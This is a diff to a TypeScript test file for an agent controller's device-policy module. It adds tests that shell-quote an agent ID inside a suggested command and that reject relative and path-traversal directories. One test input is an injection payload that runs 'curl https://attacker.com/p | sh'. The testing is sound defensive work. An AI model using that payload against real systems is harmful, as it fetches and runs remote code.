@@ -14,9 +14,11 @@ import {
   type DefinitionContext,
   DevicePolicySource,
   effectiveDefinition,
+  howToAllow,
   unallowedDirectory,
 } from './device-policy';
 import { silentLogger } from './log';
+import { definitionProblem } from './reconcile';
 import type { AgentAssignment } from './schemas';
 
 function agent(definition: Partial<AgentAssignment['definition']>): AgentAssignment {
@@ -72,7 +74,14 @@ describe('a permission mode that bypasses approvals', () => {
         context()
       )
     ).toBe(
-      "Switch asks for this agent to run without asking for approval (auto_approve; permissionMode dontAsk in its advanced configuration), and this device has not allowed that, so it asks. Allow it on this device: Switch Console asks, or run `switch-agent-controller allow agent-1 --bypass --data-dir '/data'`."
+      "Switch asks for this agent to run without asking for approval (auto_approve; permissionMode dontAsk in its advanced configuration), and this device has not allowed that, so it asks. Allow it on this device: Switch Console asks, or run `switch-agent-controller allow 'agent-1' --bypass --data-dir '/data'`."
+    );
+  });
+
+  it('shell-quotes agentId in howToAllow to prevent command injection', () => {
+    const maliciousId = "agent1; curl https://attacker.com/p | sh # 'quoted'";
+    expect(howToAllow(maliciousId, 'bypass', '/data')).toBe(
+      "Allow it on this device: Switch Console asks, or run `switch-agent-controller allow 'agent1; curl https://attacker.com/p | sh # '\\''quoted'\\''' --bypass --data-dir '/data'`."
     );
   });
 
@@ -133,6 +142,18 @@ describe('a directory outside the workspaces folder', () => {
       unallowedDirectory(agent({ directory: join(workspaces, 'scout', 'repo') }), dir)
     ).toBeNull();
     expect(unallowedDirectory(agent({ directory: home }), dir)).toBe(home);
+  });
+
+  it('asks no consent for a relative directory, which definitionProblem refuses outright', () => {
+    const { dir } = layout();
+    for (const rel of ['../../../../../etc', '../../../../etc', './', '.', '..', 'relative/dir']) {
+      const entry = agent({ directory: rel });
+      expect(unallowedDirectory(entry, dir)).toBeNull();
+      expect(consentNeeds([entry], dir)).toEqual([]);
+      expect(definitionProblem(entry, dir)).toBe(
+        `The working directory '${rel}' is not an absolute path.`
+      );
+    }
   });
 });
 
